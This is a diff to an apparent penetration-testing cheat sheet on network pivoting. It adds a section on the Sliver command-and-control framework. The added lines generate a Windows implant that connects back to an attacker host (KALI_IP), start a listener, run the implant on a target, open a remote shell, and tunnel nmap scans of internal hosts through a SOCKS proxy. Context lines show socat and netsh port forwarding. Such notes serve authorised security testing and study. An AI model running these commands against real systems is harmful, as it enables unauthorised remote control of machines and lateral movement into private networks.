@@ -80,6 +80,34 @@ socat TCP-LISTEN:4444,fork TCP:KALI_IP:4444 &
 netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=INTERNAL_TARGET
 ```
 
+## 14.4 Sliver C2
+
+```bash
+# Generate a Windows Implant 
+generate --mtls KALI_IP:443 --os windows --save /tmp/pivot.exe
+
+# Upload to target machine 
+mtls -L KALI_IP -l 443
+jobs 
+
+# Then run from Target
+./pivot.exe 
+
+sessions 
+sessions -i [session_id]
+shell
+
+# If exit from shell
+Ctrl + d
+
+# Pivot to internal network. Make sure proxychain configured. 
+socks5 start
+
+# Another terminal
+proxychains -q nmap 
+sudo proxychains -q nmap -sT -p80 -pn TARGET_IP
+```
+
 ---
 
 [← Prev: 13 — Active Directory Attacks](14-active-directory-attacks.md) | [Next: 15 — Metasploit Framework →](16-metasploit-framework.md)
